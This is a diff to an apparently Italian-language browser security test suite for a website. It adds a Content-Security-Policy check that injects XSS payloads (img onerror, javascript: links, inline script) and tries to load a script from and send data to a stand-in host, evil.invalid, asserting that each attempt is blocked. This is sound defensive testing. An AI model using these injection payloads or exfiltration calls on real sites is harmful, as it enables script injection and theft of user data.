@@ -1,7 +1,9 @@
 // Interfaccia: dati ostili nel telecomando e nelle richieste, pagina QR senza rete o senza memoria, finestra di pagamento, pannello admin.
 // uso: bash site/vercel-build.sh && node site/test/sicurezza-ui.mjs
 import http from 'node:http'; import fs from 'node:fs'; import path from 'node:path'; import { fileURLToPath } from 'node:url';
+import { createRequire } from 'node:module';
 import { chromium, porta } from './browser.mjs';
+const { protect } = createRequire(import.meta.url)('../../app/csp.js');
 const OUT = fileURLToPath(new URL('../../out', import.meta.url)), T = { '.html': 'text/html', '.js': 'text/javascript', '.css': 'text/css', '.svg': 'image/svg+xml', '.woff2': 'font/woff2', '.png': 'image/png' };
 const st = { rq: 'ok', fail: false, calls: [], lic: {}, player: 200 }; let B = 'http://x';
 const EVIL = '"><img src=x onerror="window.__xss=1">';
@@ -25,7 +27,7 @@ const srv = http.createServer(async (q, r) => {
   if (!fs.existsSync(f)) { r.writeHead(404); return r.end(); }
   let d = fs.readFileSync(f);
   if (f.endsWith('mm.js')) d = String(d).replace(/import .*supabase\.js[^']*';/, `const createClient=()=>({auth:{getSession:async()=>({data:{session:{access_token:'t',user:{id:'u',email:'a@b.it',app_metadata:{},user_metadata:{}}}}}),onAuthStateChange(){}}});`).replace(/https:\/\/tvq[^']*\/api/, B + '/api').replace(/https:\/\/tvq[^']*/, B);
-  if (f.endsWith('r.html')) d = String(d).replace(/https:\/\/tvq[^']*\/requests/, B + '/requests');
+  if (f.endsWith('r.html')) d = protect(String(d).replace(/https:\/\/tvq[^']*\/requests/, B + '/requests'), 'site');   // script cambiato dalla prova: impronte rifatte
   if (f.endsWith('link.js')) d = 'window.MMLink={rid:()=>"r",join:(o)=>{window.__net=o;return{send(){},wake(){}}}};';   // il collegamento lo fa la prova
   r.writeHead(200, { 'content-type': T[path.extname(f)] || 'application/octet-stream' }); r.end(d);
 });
@@ -55,6 +57,21 @@ ok(await clean(p) && (await p.textContent('.vote')).trim().endsWith('0'), 'richi
 p = await page(); st.rq = 'giù'; await p.goto(B + '/r/ABC123'); await p.waitForSelector('#oops:not(.hidden)'); ok(await p.isHidden('#main'), 'richieste: server giù, si vede un errore con Riprova');
 st.rq = 'ok'; await p.click('#again'); ok(await p.waitForSelector('#main:not(.hidden)').then(() => true, () => false) && await p.isHidden('#oops'), 'richieste: Riprova riapre la pagina');
 p = await page(); await p.addInitScript(() => Object.defineProperty(window, 'localStorage', { get() { throw new Error('vietata'); } })); await p.goto(B + '/r/ABC123'); ok(await p.waitForSelector('#main:not(.hidden)').then(() => true, () => false), 'richieste: funziona anche con la memoria vietata');
+
+// regole sugli script: ogni pagina le ha, uno script infilato non parte e i dati non escono verso altri indirizzi
+const all = [...fs.readdirSync(OUT).filter((x) => x.endsWith('.html')), 'player/index.html'];
+ok(all.every((f) => /<meta charset="utf-8">\n<meta http-equiv="Content-Security-Policy"/i.test(fs.readFileSync(path.join(OUT, f), 'utf8'))), 'regole sugli script in tutte le pagine');
+for (const f of ['/t', '/r/ABC123', '/account', '/player/index.html']) {
+  p = await page(); await p.goto(B + f); await W(200);
+  const got = await p.evaluate(async () => {
+    window.__xss = 0; const d = document.createElement('div'); d.innerHTML = '<img src=x onerror="window.__xss=1"><a href="javascript:window.__xss=2">x</a>'; document.body.append(d); d.querySelector('a').click();
+    const s = document.createElement('script'); s.textContent = 'window.__xss=3'; document.body.append(s);
+    const e = document.createElement('script'); e.src = 'https://evil.invalid/x.js'; const why = new Promise((r) => document.addEventListener('securitypolicyviolation', (v) => /evil/.test(v.blockedURI) && r(v.effectiveDirective))); document.body.append(e);
+    const net = new Promise((r) => document.addEventListener('securitypolicyviolation', (v) => v.effectiveDirective === 'connect-src' && r('connect-src'))); fetch('https://evil.invalid/ruba').catch(() => {});
+    const late = new Promise((r) => setTimeout(r, 1500, 'niente')); const out = [await Promise.race([why, late]), await Promise.race([net, late])]; await new Promise((r) => setTimeout(r, 200)); return [window.__xss, ...out];
+  });
+  ok(got[0] === 0 && got[1] === 'script-src-elem' && got[2] === 'connect-src', f + ': script infilati e invii verso altri siti bloccati', got);
+}
 
 // account
 p = await page({ viewport: { width: 1280, height: 900 } }); await p.route(/js\.stripe\.com/, (r) => r.fulfill({ contentType: 'text/javascript', body: 'window.Stripe=()=>({elements:()=>({create:()=>({on:(e,f)=>setTimeout(f,50),mount(){window.__mounted=(window.__mounted||0)+1}})})})' }));
